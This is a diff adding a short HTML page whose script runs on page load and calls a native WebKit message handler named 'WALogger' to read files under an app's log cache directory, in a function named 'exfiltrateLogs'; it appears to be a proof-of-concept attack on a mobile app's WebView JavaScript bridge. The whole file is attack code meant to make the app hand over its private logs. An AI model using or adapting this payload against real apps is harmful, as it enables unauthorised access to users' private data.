@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+    function exfiltrateLogs() {
+        try {
+            if (window.webkit && window.webkit.messageHandlers) {
+                window.webkit.messageHandlers.WALogger.postMessage({
+                    action: "read_logs",
+                    path: "/Library/Caches/Logs/"
+                });
+            } else {
+                console.log("Bridge não encontrada ou já foi usada");
+            }
+        } catch (e) {
+            console.error("Erro na ponte:", e);
+        }
+    }
+    window.onload = exfiltrateLogs;
+</script>
+</body>
+</html>
